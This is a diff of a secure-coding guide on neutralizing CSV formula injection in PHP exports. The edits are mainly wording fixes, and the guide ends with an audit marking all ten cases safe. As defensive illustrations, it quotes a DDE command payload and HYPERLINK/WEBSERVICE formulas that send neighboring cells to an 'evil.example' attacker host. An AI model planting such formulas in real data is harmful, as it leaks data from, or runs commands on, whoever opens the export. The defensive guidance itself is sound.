@@ -8,7 +8,7 @@ related: [csv-bulk-import, data-export-api, sql-injection]
 
 # Prevent CSV / Spreadsheet Formula Injection on Export
 
-When your API exports user-supplied data as CSV, the danger is not on your server — it is on the **recipient's spreadsheet**. Excel, Google Sheets, and LibreOffice treat a cell whose text begins with `=`, `+`, `-`, `@`, a tab (`\t`), or a carriage return (`\r`) as a **formula**. An attacker who can get a string like `=cmd|'/c calc'!A0` or `=HYPERLINK("https://evil.example/?"&A1)` into your database will have it execute (DDE) or exfiltrate the row when an admin opens the exported file.
+When your API exports user-supplied data as CSV, the danger is not on your server — it is in the **recipient's spreadsheet**. Excel, Google Sheets, and LibreOffice treat a cell whose text begins with `=`, `+`, `-`, `@`, a tab (`\t`), or a carriage return (`\r`) as a **formula**. An attacker who can get a string like `=cmd|'/c calc'!A0` or `=HYPERLINK("https://evil.example/?"&A1)` into your database can make it run a command (via DDE) or exfiltrate the row when an admin opens the exported file.
 
 This is **CSV injection** (a.k.a. formula injection). It is an *output-encoding* problem at the export boundary — distinct from [SQL injection](sql-injection.md) (a query problem) and from [CSV bulk import](csv-bulk-import.md) (an input problem).
 
@@ -24,7 +24,7 @@ Store this as a perfectly valid "display name", then export the table to CSV and
 =HYPERLINK("https://evil.example/leak?d="&A1&A2, "Click for refund")
 ```
 
-- `=...HYPERLINK...` — exfiltrates neighbouring cells to an attacker URL when clicked.
+- `=...HYPERLINK...` — exfiltrates neighboring cells to an attacker-controlled URL when clicked.
 - `=WEBSERVICE("https://evil.example/?"&A1)` — exfiltrates **with no click** in older Excel.
 - `=cmd|'/c calc'!A0` — DDE; can run a local command after a confirmation dialog.
 
@@ -57,13 +57,13 @@ function neutralizeCsvCell(string $value): string
 }
 ```
 
-The `!is_numeric()` guard is the part most implementations get wrong: blindly prefixing every `-`/`+` turns the legitimate number `-50` into the text `'-50`, breaking sums in the recipient's sheet. Numbers pass through; only formula-shaped strings get quoted.
+The `!is_numeric()` guard is the part most implementations get wrong: blindly prefixing every `-`/`+` turns the legitimate number `-50` into the text `'-50`, breaking sums in the recipient's sheet. Numbers pass through; only formula-shaped strings get the `'` prefix.
 
 ---
 
 ## 3. Combine with RFC 4180 quoting
 
-Neutralization handles formulas; you still need correct quoting so values containing commas, quotes, or newlines do not break the column structure (a separate injection vector). Let `fputcsv` do it, with `escape=""` for strict [RFC 4180](https://www.rfc-editor.org/rfc/rfc4180) behaviour (no backslash escaping):
+Neutralization handles formulas; you still need correct quoting so values containing commas, quotes, or newlines do not break the column structure (a separate injection vector). Let `fputcsv` do it, with `escape=""` for strict [RFC 4180](https://www.rfc-editor.org/rfc/rfc4180) behavior (no backslash escaping):
 
 ```php
 $fp = fopen('php://temp', 'r+');
@@ -92,7 +92,7 @@ he said "hi"               → "he said ""hi"""
 
 ## 4. Return it as a download response
 
-Build the PSR-7 response in the handler. Two more header-level details matter:
+Build the PSR-7 response in the handler. Three more details matter:
 
 ```php
 $filename = 'export-' . date('Ymd') . '.csv';
@@ -125,13 +125,13 @@ Keep the neutralization in the export layer (a small `CsvWriter` value object), 
 ### V-02 — DDE command execution (`=cmd|...`) ✅ SAFE
 
 **Risk**: `=cmd|'/c calc'!A0` triggers DDE and can run a local command.
-**Finding**: SAFE — the payload starts with `=` and is not numeric, so it is quoted (`"'=cmd|'/c calc'!A0"`).
+**Finding**: SAFE — the payload starts with `=` and is not numeric, so it is prefixed with `'` (`"'=cmd|'/c calc'!A0"`).
 
 ---
 
 ### V-03 — Data exfiltration via `WEBSERVICE`/`HYPERLINK` ✅ SAFE
 
-**Risk**: `=WEBSERVICE("https://evil/?"&A1)` leaks neighbouring cells, sometimes without a click.
+**Risk**: `=WEBSERVICE("https://evil/?"&A1)` leaks neighboring cells, sometimes without a click.
 **Finding**: SAFE — neutralized identically; the leading `=` is defused before the function name is reached.
 
 ---
@@ -145,8 +145,8 @@ Keep the neutralization in the export layer (a small `CsvWriter` value object), 
 
 ### V-05 — Tab / carriage-return prefix bypass ✅ SAFE
 
-**Risk**: A leading `\t` or `\r` is stripped by some parsers, exposing a `=` underneath (`\t=1+1`).
-**Finding**: SAFE — `\t` and `\r` are themselves in the `$dangerous` set, so the whole cell is quoted before any stripping.
+**Risk**: A leading `\t` or `\r` is stripped by some parsers, exposing an `=` underneath (`\t=1+1`).
+**Finding**: SAFE — `\t` and `\r` are themselves in the `$dangerous` set, so the cell is prefixed with `'` before any stripping.
 
 ---
 
@@ -200,7 +200,7 @@ Keep the neutralization in the export layer (a small `CsvWriter` value object), 
 | V-09 | Negative-number mangling | ✅ SAFE |
 | V-10 | Defense centralization | ✅ SAFE |
 
-**10 SAFE, 0 EXPOSED.** No critical findings. The neutralize-leading-character rule (with a numeric guard) plus RFC 4180 quoting and an `attachment` download response closes the CSV-injection surface. The one residual caveat is human: the neutralizing `'` is visible as a leading apostrophe in some non-spreadsheet CSV parsers — acceptable, since the alternative is code execution in the recipient's spreadsheet.
+**10 SAFE, 0 EXPOSED.** No critical findings. The neutralize-leading-character rule (with a numeric guard) plus RFC 4180 quoting and an `attachment` download response closes the CSV-injection surface. The one residual caveat is cosmetic: the neutralizing `'` is visible as a leading apostrophe in some non-spreadsheet CSV parsers — acceptable, since the alternative is code execution in the recipient's spreadsheet.
 
 ---
 
